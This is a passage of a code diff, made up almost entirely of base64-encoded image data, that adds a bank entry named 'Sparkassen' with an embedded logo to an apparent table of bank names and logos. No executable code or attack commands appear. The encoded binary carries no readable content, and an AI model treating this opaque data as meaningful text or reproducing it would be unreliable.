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'
+  },
+  sparkasse: {
+    name: 'Sparkassen',
+    logo: 'data:image/png;base64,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